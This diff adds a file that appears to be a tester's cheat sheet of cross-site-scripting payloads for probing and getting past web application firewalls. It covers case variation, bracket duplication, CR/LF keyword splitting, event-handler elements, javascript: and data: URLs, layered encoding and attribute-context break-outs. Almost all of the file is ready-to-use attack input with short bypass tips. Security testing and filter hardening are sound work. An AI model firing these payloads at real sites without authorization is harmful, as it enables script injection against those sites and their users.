@@ -1,0 +1,53 @@
+# WAF/filter CHARACTERIZATION probes — send these individually and record two columns: CATCH
+# (blocked) vs BYPASS (gets through). Don't spray; learn the rules first. Source: arson/arsinsecurity
+# XSS methodology. Use a canary (e.g. arson) inside payloads so you can auto-scroll to each reflection.
+
+## Baseline (confirm the WAF reacts at all — the "loudest" probe)
+<script>alert(1)</script>
+
+## Case variation (often fails, always try)
+<sCrIpT>alert(1)</sCrIpT>
+
+## Duplicated char — defeats a single .replace() (vs .replaceAll()); more for server-side validation
+<<script>alert(1)</script>
+<<sCrIpT>
+
+## Extra/injected bracket to break the WAF regex (worked in the source)
+<<script>
+<scr<ipt>
+
+## CR/LF injection to split a blocked keyword (URL-encoded)
+%0D%0A            # CR LF
+scri%0Apt         # split "script"
+alert%0D(1)
+
+## String concatenation / + to reassemble a blocked keyword
+"scr"+"ipt"
+
+## Backticks instead of () — test alert-keyword blocking
+alert`arson`
+
+## Element switch — if <script>/<svg> blocked, test which elements ARE allowed, then use those:
+<img>
+<img src=x onerror=alert(1)>      # full form often blocked even if <img> allowed
+<a href=javascript:alert(1)>x</a>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+
+## javascript: scheme / data URLs (often unfiltered)
+javascript:alert(1)
+data:text/html,<script>alert(1)</script>
+
+## Encoder-break fuzz (make the sanitizer emit the RAW char, esp. a raw " in attribute context)
+# try each of these encoding classes on the reflected value (SecLists fuzzing sets):
+#   uri-hex, double-uri-hex, unicode, double-url/hex, special-characters, null-byte (%00)
+%22 %2522 %252522        # double quote at increasing encode depth — watch for a RAW " coming back
+
+## HTML-entity-encoded javascript: (bypasses some filters in a URL/href param) — user tip
+url=%26%2302java%26%23115cript:alert(document.domain)
+
+## Attribute-context break-out — the ONLY lever is a RAW double quote:
+"><script>alert(1)</script>
+" onmouseover=alert(1) x="
+'-alert(1)-'             # single-quote/JS-string context
+`-alert(1)-`
